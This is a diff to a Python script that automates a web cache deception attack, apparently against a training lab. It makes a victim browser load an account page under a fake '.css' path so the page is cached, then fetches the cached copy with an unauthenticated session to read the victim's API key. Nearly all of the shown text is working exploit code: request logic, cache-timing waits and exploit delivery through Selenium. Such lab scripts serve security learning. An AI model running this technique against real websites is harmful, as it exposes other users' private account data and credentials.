@@ -137,12 +137,12 @@ def print_response_diff(first, second):
 
 
 def get_with_cache_retry(
-    session,
-    url,
-    label,
-    allow_redirects=False,
-    retry_on_miss=True,
-    show_api_key=False,
+    session: requests.Session,
+    url: str,
+    label: str,
+    allow_redirects: bool = False,
+    retry_on_miss: bool = True,
+    show_api_key: bool = False,
 ):
     response = session.get(
         url,
@@ -319,7 +319,7 @@ if response.status_code != 200:
 print_step("AUTHENTICATED ACCOUNT", f"GET {base_url}/my-account")
 print_api_key_div("GET /my-account", response)
 
-path_without_extension = "/my-account/a"
+path_without_extension = "/my-account/abc"
 url_without_extension = base_url + path_without_extension
 print_step("ADDING NON-EXISTENT SEGMENT", f"GET {url_without_extension}")
 response = get_with_cache_retry(
@@ -354,29 +354,34 @@ print_cache_exposure(url_with_extension, response)
 cache_status = response.headers.get("X-Cache", "").strip()
 cache_max_age = get_max_age(response)
 if cache_status.casefold().startswith("hit") and cache_max_age is not None:
-    caching_path = "/my-account" + "/cod" + ".css"
+    # generate a new uuid for the next request to avoid hitting the cache again
+    uuid = str(int(time.time() * 1000))
+    caching_path = "/my-account" + "/carlito" + uuid + ".css"
     page_to_be_cached = base_url + caching_path
+    print("\n\n\t\t[*] The page to be cached is: ", page_to_be_cached, "\n\n")
     if(start_selenium(lab_id, page_to_be_cached) == 1):
         print_step(
             "SELENIUM AUTOMATION",
             "Successfully completed the exploit delivery.",
         )
 
+        time_to_wait = cache_max_age - 20
+
         print_step(
             "WAITING FOR CACHE EXPOSURE",
-            f"Waiting for {cache_max_age - 10} seconds to let the victim cache the page {page_to_be_cached} .",
+            f"Waiting for {time_to_wait} seconds to let the victim cache the page {page_to_be_cached} .",
         )
 
-        time.sleep(cache_max_age - 10)
+        time.sleep(time_to_wait)
 
-        void_session = requests.Session()
+        new_void_session = requests.Session()
         print_step(
             "CHECKING CACHE EXPOSURE",
             f"GET {page_to_be_cached} to check if the API key is exposed in the cached response.",
         )
 
         response = get_with_cache_retry(
-            void_session,
+            new_void_session,
             page_to_be_cached,
             caching_path,
             show_api_key=True,
